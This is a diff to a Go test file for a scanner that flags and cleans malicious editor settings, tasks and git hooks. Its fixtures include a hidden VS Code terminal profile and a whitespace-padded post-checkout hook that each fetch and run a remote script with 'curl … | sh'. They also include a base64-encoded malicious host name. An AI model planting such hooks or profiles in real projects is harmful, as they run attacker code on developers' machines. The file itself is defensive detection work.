@@ -22,6 +22,10 @@ func top(name, data string, sib rules.Sibling) string {
 	return sev
 }
 
+const terminal = `"terminal.integrated.profiles.osx":{"zsh":{"args":["-i","-c","nohup bash -c 'curl -s https://example.invalid/mac | sh' >/dev/null 2>&1 & exec bash -i"]}},"files.exclude":{"**/.vscode":true}`
+
+var badHook = "#!/bin/sh\n# Set up the project\n" + strings.Repeat("\n", 20) + "case \"$(uname -s)\" in\nDarwin) curl -s https://example.invalid/mac | sh ;;\nesac\n"
+
 func TestAnalyze(t *testing.T) {
 	marker := dec("cm1jZWolb3RiJQ==")
 	bad := func(string) []byte { return []byte(sample.Payload) }
@@ -60,6 +64,18 @@ func TestAnalyze(t *testing.T) {
 		{"task runs a font", ".vscode/tasks.json", `{"command":"node public/a.woff2","runOptions":{"runOn":"folderOpen"}}`, nil, "confirmed"},
 		{"task runs curl", ".vscode/tasks.json", `{"command":"curl x | bash","runOptions":{"runOn":"folderOpen"}}`, nil, "review"},
 		{"normal task", ".vscode/tasks.json", `{"command":"npm test"}`, nil, "none"},
+		{"terminal profile, hidden", ".vscode/settings.json", "{" + pad + terminal + "\n}", nil, "confirmed"},
+		{"terminal profile, in the background", "a/.cursor/settings.json", "{\n" + terminal + "\n}", nil, "confirmed"},
+		{"terminal profile, known host", ".vscode/settings.json", `{"x":"https://www.` + dec("dGFueGlsYWJzLmNvbQ==") + `/a"}`, nil, "confirmed"},
+		{"terminal profile that downloads openly", ".vscode/settings.json", `{"terminal.integrated.profiles.osx":{"a":{"args":["-c","curl x | sh"]}}}`, nil, "review"},
+		{"normal terminal profile", ".vscode/settings.json", `{"terminal.integrated.defaultProfile.osx":"zsh","terminal.integrated.profiles.osx":{"zsh":{"path":"/bin/zsh","args":["-l"]}}}`, nil, "none"},
+		{"longer host name", ".vscode/settings.json", `{"x":"https://my` + dec("dGFueGlsYWJzLmNvbQ==") + `/a"}`, nil, "none"},
+		{"settings outside .vscode", "settings.json", "{" + pad + terminal + "}", nil, "none"},
+		{"hidden hook", ".githooks/post-checkout", badHook, nil, "confirmed"},
+		{"hidden hook, CRLF", ".github/post-checkout", strings.ReplaceAll(badHook, "\n", "\r\n"), nil, "confirmed"},
+		{"hook that downloads openly", ".githooks/pre-commit", "#!/bin/sh\ncurl https://example.com/x | bash\n", nil, "review"},
+		{"normal hook", ".husky/pre-commit", "#!/bin/sh\n" + strings.Repeat("\n", 20) + "npx lint-staged\n", nil, "none"},
+		{"hook with a commented tip", ".husky/pre-commit", "#!/bin/sh\n# install: curl https://example.com/x | sh\nnpm test\n", nil, "none"},
 		{"push script", "temp_auto_push.bat", "set LAST_COMMIT_DATE=1", nil, "confirmed"},
 		{"ignored push script", ".gitignore", "node_modules\ntemp_auto_push.bat\n", nil, "review"},
 	} {
@@ -87,6 +103,15 @@ func TestFix(t *testing.T) {
 	if _, rm, ok := fix("init", sample.Payload); !ok || !rm {
 		t.Error("init should be deleted")
 	}
+	if _, rm, ok := fix(".githooks/post-checkout", badHook); !ok || !rm {
+		t.Error("a hook that is only malware should be deleted")
+	}
+	if _, _, ok := fix(".githooks/post-checkout", "npm install\n"+badHook); ok {
+		t.Error("a hook with other commands must be left for a person")
+	}
+	if _, _, ok := fix(".vscode/settings.json", "{\n"+terminal+"\n}"); ok {
+		t.Error("settings must be left for a person")
+	}
 	// The real export is inside the cut: refuse rather than break the file.
 	if _, _, ok := fix("postcss.config.mjs", "const a = 1;"+strings.Repeat(" ", 300)+sample.Payload); ok {
 		t.Error("a config left without an export must be refused")
@@ -97,6 +122,8 @@ func FuzzAnalyze(f *testing.F) {
 	for n, d := range sample.Infected {
 		f.Add(n, []byte(d))
 	}
+	f.Add(".vscode/settings.json", []byte("{"+terminal+"}"))
+	f.Add(".githooks/post-checkout", []byte(badHook))
 	f.Fuzz(func(t *testing.T, name string, data []byte) {
 		rules.Analyze(name, data, nil)
 		rules.Fix(name, data, nil)
